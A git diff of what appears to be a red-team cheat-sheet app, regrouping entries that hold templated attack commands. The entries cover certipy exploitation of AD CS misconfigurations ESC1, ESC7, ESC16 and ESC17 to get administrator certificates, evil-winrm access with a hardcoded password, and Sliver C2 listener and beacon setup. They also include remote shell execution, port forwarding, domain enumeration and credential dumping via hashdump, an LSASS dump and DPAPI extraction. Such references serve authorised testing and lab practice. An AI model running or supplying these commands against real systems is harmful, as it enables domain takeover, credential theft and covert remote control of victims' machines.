@@ -359,10 +359,14 @@ smbclient.py -k -no-pass '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}'
         chapter_commands: [
             {
                 "title": "Ticket attacks (certipy)",
-                "explanation": "Use 'certipy' to scan for vulnerable Active Directory Certificate Services (AD CS)",
+                "explanation": "Use 'certipy' to scan for and exploit vulnerable Active Directory Certificate Services (AD CS) - ESC1, ESC7, ESC16, ESC17",
                 "language": bash,
-                "command": "certipy - ESC1",
-                "command_variation": `##### REQUIREMENTS:
+                "command": "certipy # ESC, ticket attacks (ESC1, ESC7, ESC16, ESC17)",
+                "command_variation": ``,
+                "command_list": [
+                    {
+                        "description": "ESC1",
+                        "command": `##### REQUIREMENTS:
 # it is verified that the CA is vulnerable to the ESC1 template attack, utilizing the following command:
 certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {{RHOST}} -vulnerable -enabled
 
@@ -393,13 +397,10 @@ certipy auth -pfx "administrator.pfx" -dc-ip '{{RHOST}}' -username 'administrato
 ...
 
 ##### END EXPLOITATION`
-            },
-            {
-                "title": "Ticket attacks (certipy)",
-                "explanation": "Use 'certipy-ad' to scan for vulnerable Active Directory Certificate Services (AD CS)",
-                "language": bash,
-                "command": "certipy - ESC7",
-                "command_variation": `##### REQUIREMENTS:
+                    },
+                    {
+                        "description": "ESC7",
+                        "command": `##### REQUIREMENTS:
 # it is verified that the CA is vulnerable to the ESC7 template attack, utilizing the following command:
 certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {{RHOST}} -vulnerable -enabled
 
@@ -436,13 +437,10 @@ certipy req -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p '{{PASSWORD}}' -ca '{{CA
 certipy auth -pfx administrator.pfx
 
 ##### END EXPLOITATION`
-            },
-            {
-                "title": "Ticket attacks (certipy)",
-                "explanation": "Use 'certipy-ad' to scan for vulnerable Active Directory Certificate Services (AD CS)",
-                "language": bash,
-                "command": "certipy - ESC16",
-                "command_variation": `##### REQUIREMENTS:
+                    },
+                    {
+                        "description": "ESC16",
+                        "command": `##### REQUIREMENTS:
 # it is verified that the CA is vulnerable to the ESC16 template attack, utilizing the following command (certipy v5.02 or above is needed for ESC16):
 certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {{RHOST}} -vulnerable -enabled
 
@@ -473,13 +471,10 @@ certipy account -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p "{{PASSWORD}}" -dc-i
 certipy auth -dc-ip "{{RHOST}}" -pfx 'administrator.pfx' -username 'administrator' -domain "{{DOMAIN}}.{{ROOTDNS}}"
 
 ##### END EXPLOITATION`
-            },
-            {
-                "title": "Ticket attacks (certipy)",
-                "explanation": "Use 'certipy' to scan for vulnerable Active Directory Certificate Services (AD CS)",
-                "language": bash,
-                "command": "certipy - ESC17",
-                "command_variation": `##### REQUIREMENTS:
+                    },
+                    {
+                        "description": "ESC17",
+                        "command": `##### REQUIREMENTS:
 # it is verified that the CA is vulnerable to the ESC17 template attack, utilizing the following command:
 certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {{RHOST}} -vulnerable -enabled
 
@@ -513,6 +508,8 @@ wsuks --serve-only --WSUS-Server wsus.{{DOMAIN}}.{{ROOTDNS}} --tls-cert <wsus_ho
 evil-winrm -i {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -u tempUserG -p DiffPword951
 
 ##### END EXPLOITATION`
+                    },
+                ]
             },
         ]
     },
@@ -814,11 +811,15 @@ impacket-getST -spn 'HTTP/WEB01.pirate.htb' -impersonate "administrator" 'pirate
         chapter: "5. C2 framework: sliver",
         chapter_commands: [
             {
-                "title": "sliver C2 - initialize / startup",
-                "explanation": "Initialize the sliver C2",
+                "title": "Utilizing 'sliver' C2 framework",
+                "explanation": "Use the 'sliver' C2 framework to setup listeners/beacons, execute commands, port forward, enumerate the domain and attack credentials",
                 "language": bash,
-                "command": "sliver C2 - initialize / startup",
-                "command_variation": `# 1. import the config in the sliver-client
+                "command": "sliver C2 # startup, commands, port forwarding, beacons, armory, domain enumeration, credentials",
+                "command_variation": ``,
+                "command_list": [
+                    {
+                        "description": "initialize / startup",
+                        "command": `# 1. import the config in the sliver-client
 ./sliver-client_linux import red_127.0.0.1.cfg
 
 # 2. start the sliver-client
@@ -827,23 +828,17 @@ impacket-getST -spn 'HTTP/WEB01.pirate.htb' -impersonate "administrator" 'pirate
 # 3. start the sliver-server in 
 multiplayer
 `
-            },
-            {
-                "title": "sliver C2 - execute commands",
-                "explanation": "Execute shell commands",
-                "language": bash,
-                "command": "sliver C2 - execute commands",
-                "command_variation": `# 1. execute a shell command
+                    },
+                    {
+                        "description": "execute commands",
+                        "command": `# 1. execute a shell command
 execute -o cmd /c "whoami /all"
 execute -o powershell -ep bypass -c "whoami /all"
 `
-            },
-            {
-                "title": "sliver C2 - port forwarding",
-                "explanation": "Port forward on sliver to your localhost",
-                "language": bash,
-                "command": "sliver C2 - port forwarding",
-                "command_variation": `# 1. Execute the following command (within an active session)
+                    },
+                    {
+                        "description": "port forwarding",
+                        "command": `# 1. Execute the following command (within an active session)
 # Bind local port 50985 on your own operator host (the Sliver client, NOT the C2 server)
 portfwd add --bind 127.0.0.1:50985 -r {{RHOST}}:5985
 
@@ -855,13 +850,10 @@ portfwd rm -i <ID>
 
 # 3. View all rules
 portfwd`
-            },
-            {
-                "title": "sliver C2 - listeners, beacons and sessions",
-                "explanation": "Generate a beacon using sliver c2 framework",
-                "language": bash,
-                "command": "sliver C2 - listeners, beacons and sessions",
-                "command_variation": `# generate a beacon with listeners
+                    },
+                    {
+                        "description": "listeners, beacons and sessions",
+                        "command": `# generate a beacon with listeners
 # 1. Setup a listener on {{LPORT}}
 https -l {{LPORT}}
 mtls -l {{LPORT}}
@@ -892,13 +884,10 @@ interactive
 # list the number of tasks a beacon has
 tasks
 `
-            },
-            {
-                "title": "sliver C2 - armory modules",
-                "explanation": "Generate a beacon using sliver c2 framework",
-                "language": bash,
-                "command": "sliver C2 - armory modules",
-                "command_variation": `# 1. Execute the command (within an active session)
+                    },
+                    {
+                        "description": "armory modules",
+                        "command": `# 1. Execute the command (within an active session)
 armory
 
 # 2. Then execute to install a specific module
@@ -906,25 +895,19 @@ armory install <module>
 
 # 3. Install all modules
 armory install all`
-            },
-            {
-                "title": "sliver C2 - domain enumeration",
-                "explanation": "enumerate the domain utilizing sliver",
-                "language": bash,
-                "command": "sliver C2 - domain enumeration",
-                "command_variation": `# 1. utilize sharphound for domain enumeration (bloodhound compatible).
+                    },
+                    {
+                        "description": "domain enumeration",
+                        "command": `# 1. utilize sharphound for domain enumeration (bloodhound compatible).
 sharp-hound-4 -s -t 300 -- -c all --zipfilename sharphound_out.zip
 
 # AD enumeration
 # c2tc-domaininfo - gain generic information about the domain you are in
 c2tc-domaininfo`
-            },
-            {
-                "title": "sliver C2 - credential attacks",
-                "explanation": "Extract credentials as a administrator on a box",
-                "language": bash,
-                "command": "sliver C2 - credential attacks",
-                "command_variation": `# 1. dump the hashes
+                    },
+                    {
+                        "description": "credential attacks",
+                        "command": `# 1. dump the hashes
 hashdump
                 
 # 2. dump LSA secrets
@@ -933,6 +916,8 @@ procdump --pid 524 --save /tmp/lsass.dmp
                 
 # 3. dump DPAPI creds
 sharpdpapi machinecredentials`
+                    },
+                ]
             },
         ]
     }
